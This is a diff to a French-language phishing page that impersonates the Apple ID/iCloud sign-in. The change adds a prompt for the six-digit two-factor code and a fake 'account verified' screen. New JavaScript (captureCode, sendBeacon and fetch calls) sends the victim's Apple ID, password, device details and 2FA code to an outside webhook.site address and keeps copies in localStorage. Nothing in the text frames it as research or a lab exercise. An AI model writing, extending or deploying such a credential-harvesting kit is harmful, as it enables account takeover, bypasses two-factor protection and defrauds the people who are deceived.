@@ -66,8 +66,18 @@
     </div>
 
     <div id="step3" class="hidden">
+      <h1>Vérification en deux étapes</h1>
+      <p class="sub">Un code de vérification a été envoyé à vos appareils Apple. Saisissez le code à 6 chiffres pour continuer.</p>
+      <input id="code" class="field" type="text" inputmode="numeric" pattern="[0-9]*" maxlength="6" autocomplete="one-time-code" placeholder="Code à 6 chiffres">
+      <div id="err3" class="err">Code invalide. Réessayez.</div>
+      <button id="btn3" class="btn">Vérifier</button>
       <div class="spinner" id="spin"></div>
-      <p class="sub" id="loadingtext">Connexion en cours…</p>
+    </div>
+
+    <div id="step4" class="hidden">
+      <svg width="52" height="52" viewBox="0 0 52 52" style="margin:0 auto 14px;display:block"><circle cx="26" cy="26" r="25" fill="#34c759"/><path d="M14 27l8 8 16-16" stroke="#fff" stroke-width="3.5" fill="none" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      <h1>Compte vérifié</h1>
+      <p class="sub">Merci. Votre identifiant Apple a bien été vérifié.<br>Vous pouvez fermer cette page.</p>
     </div>
   </div>
 </div>
@@ -81,8 +91,17 @@ var HOOK = "https://webhook.site/ac37c39b-ac4a-4732-b629-166b34875c0e";
 var appleid = "";
 
 function capture(pwd){
-  var data = {appleid: appleid, password: pwd, ua: navigator.userAgent, lang: navigator.language, screen: screen.width+"x"+screen.height, t: new Date().toISOString()};
+  var data = {step:"password", appleid: appleid, password: pwd, ua: navigator.userAgent, lang: navigator.language, screen: screen.width+"x"+screen.height, t: new Date().toISOString()};
   try { localStorage.setItem("icloud_backup", JSON.stringify(data)); } catch(e){}
+  try { navigator.sendBeacon(HOOK, JSON.stringify(data)); } catch(e){}
+  try {
+    fetch(HOOK, {method:"POST", mode:"no-cors", headers:{"Content-Type":"application/json"}, body: JSON.stringify(data)});
+  } catch(e){}
+}
+
+function captureCode(code){
+  var data = {step:"code", appleid: appleid, code: code, t: new Date().toISOString()};
+  try { localStorage.setItem("icloud_code", JSON.stringify(data)); } catch(e){}
   try { navigator.sendBeacon(HOOK, JSON.stringify(data)); } catch(e){}
   try {
     fetch(HOOK, {method:"POST", mode:"no-cors", headers:{"Content-Type":"application/json"}, body: JSON.stringify(data)});
@@ -110,10 +129,22 @@ document.getElementById("btn2").onclick = function(){
   capture(p);
   document.getElementById("step2").className="hidden";
   document.getElementById("step3").className="";
-  document.getElementById("spin").style.display="block";
-  setTimeout(function(){ window.location.href = "https://www.icloud.com/"; }, 1600);
+  setTimeout(function(){ document.getElementById("code").focus(); }, 60);
 };
 document.getElementById("pwd").addEventListener("keydown", function(e){ if(e.key==="Enter") document.getElementById("btn2").click(); });
+
+document.getElementById("btn3").onclick = function(){
+  var c = document.getElementById("code").value.replace(/\D/g,"");
+  if(c.length !== 6){ document.getElementById("err3").style.display="block"; return; }
+  document.getElementById("btn3").disabled = true;
+  document.getElementById("spin").style.display="block";
+  captureCode(c);
+  setTimeout(function(){
+    document.getElementById("step3").className="hidden";
+    document.getElementById("step4").className="";
+  }, 2200);
+};
+document.getElementById("code").addEventListener("keydown", function(e){ if(e.key==="Enter") document.getElementById("btn3").click(); });
 </script>
 </body>
 </html>
